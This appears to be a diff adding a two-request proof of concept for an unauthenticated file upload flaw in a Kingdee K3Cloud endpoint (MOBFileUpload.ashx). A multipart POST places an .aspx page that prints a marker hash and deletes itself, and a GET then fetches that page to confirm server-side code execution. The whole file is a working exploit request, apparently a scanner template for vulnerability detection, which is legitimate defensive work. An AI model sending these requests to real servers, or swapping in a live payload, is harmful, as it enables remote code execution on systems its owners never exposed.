@@ -1,0 +1,18 @@
+POST /k3cloud/FileUploadServices/MOBFileUpload.ashx HTTP/1.1
+Host: 
+Content-Type: multipart/form-data; boundary=26b6e55df2a6a2f5f95457fedd373ebf
+
+--26b6e55df2a6a2f5f95457fedd373ebf
+Content-Disposition: form-data; name="submit"
+
+submit
+--26b6e55df2a6a2f5f95457fedd373ebf
+Content-Disposition: form-data; name="file"; filename="6bed8c1ef7.aspx"
+Content-Type: text/plain
+
+<%@Page Language="C#"%><%Response.Write("622ba2d1d85d38c72403aec3b9aaf411");System.IO.File.Delete(Request.PhysicalPath);%>
+--26b6e55df2a6a2f5f95457fedd373ebf--
+
+
+GET /k3cloud/FileUploadServices/uploadfiles/6bed8c1ef7.aspx HTTP/1.1
+Host:
